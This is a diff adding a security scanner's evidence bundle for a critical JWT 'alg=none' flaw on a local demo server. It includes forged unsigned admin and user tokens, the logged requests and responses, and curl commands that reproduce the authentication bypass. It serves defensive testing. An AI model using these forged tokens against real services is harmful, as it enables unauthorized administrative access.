@@ -1,0 +1,43 @@
+# AegisOps evidence bundle
+# Finding: JWT alg=none accepted: unsigned token authenticates as admin
+# Severity: critical · Check: jwt-none
+# Bundle sha256: 9831b31f587d1a2ffdc9c22689659c5cb5681c45204bf7d806e749405f91d423
+
+GET http://127.0.0.1:8765/api/profile HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZWdpc29wcy1wcm9iZSIsInJvbGUiOiJhZG1pbiJ9.
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Mon, 07 Dec 2026 12:00:40 GMT
+Content-Type: application/json
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+{"user": "aegisops-probe", "role": "admin", "secret": "demo-admin-data"}
+
+--- reproducible curl ---
+curl -i http://127.0.0.1:8765/api/profile -H 'Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZWdpc29wcy1wcm9iZSIsInJvbGUiOiJhZG1pbiJ9.'
+
+GET http://127.0.0.1:8765/api/profile HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZWdpc29wcy1wcm9iZSIsInJvbGUiOiJ1c2VyIn0.
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Mon, 07 Dec 2026 12:00:40 GMT
+Content-Type: application/json
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+{"user": "aegisops-probe", "role": "user"}
+
+--- reproducible curl ---
+curl -i http://127.0.0.1:8765/api/profile -H 'Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZWdpc29wcy1wcm9iZSIsInJvbGUiOiJ1c2VyIn0.'
+
